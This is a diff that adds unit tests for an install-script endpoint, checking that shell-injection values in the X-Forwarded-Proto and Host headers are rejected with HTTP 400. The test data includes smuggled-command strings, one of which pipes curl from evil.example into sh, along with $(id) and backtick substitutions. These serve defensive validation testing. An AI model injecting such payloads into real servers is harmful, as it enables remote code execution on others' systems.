@@ -83,6 +83,38 @@ class InstallScriptTest(TempDBTestCase):
                 r = c.get("/install.sh")
         self.assertEqual(r.status_code, 503)
 
+    def test_rejects_malicious_forwarded_proto_and_host_headers(self):
+        """Shell injection via X-Forwarded-Proto or Host must be rejected with 400."""
+        bad_protos = [
+            'https"; curl evil.example | sh; #',
+            "https$(id)",
+            "javascript",
+            "ftp",
+            "https`id`",
+        ]
+        bad_hosts = [
+            'example.com"; id; #',
+            "example.com$(id)",
+            "example.com/evil",
+            "example.com:99999",
+            "example.com:abc",
+            "bad host",
+        ]
+        with self.client() as c:
+            for proto in bad_protos:
+                r = c.get("/install.sh", headers={"X-Forwarded-Proto": proto})
+                self.assertEqual(r.status_code, 400, f"proto {proto!r} was not rejected: {r.status_code}")
+            for host in bad_hosts:
+                r = c.get("/install.sh", headers={"Host": host})
+                self.assertEqual(r.status_code, 400, f"host {host!r} was not rejected: {r.status_code}")
+
+    def test_accepts_valid_hosts_and_ports(self):
+        with self.client() as c:
+            for host in ("usage.example.com", "usage.example.com:8443", "127.0.0.1:5000", "[::1]:5000"):
+                r = c.get("/install.sh", headers={"X-Forwarded-Proto": "https", "Host": host})
+                self.assertEqual(r.status_code, 200, f"valid host {host!r} rejected: {r.text}")
+                self.assertIn(f'TOKENFOLD_URL_DEFAULT="https://{host}"', r.text)
+
 
 class WatchModePlistTest(unittest.TestCase):
     """Part C: the opt-in launchd watch-mode template + installer wiring.
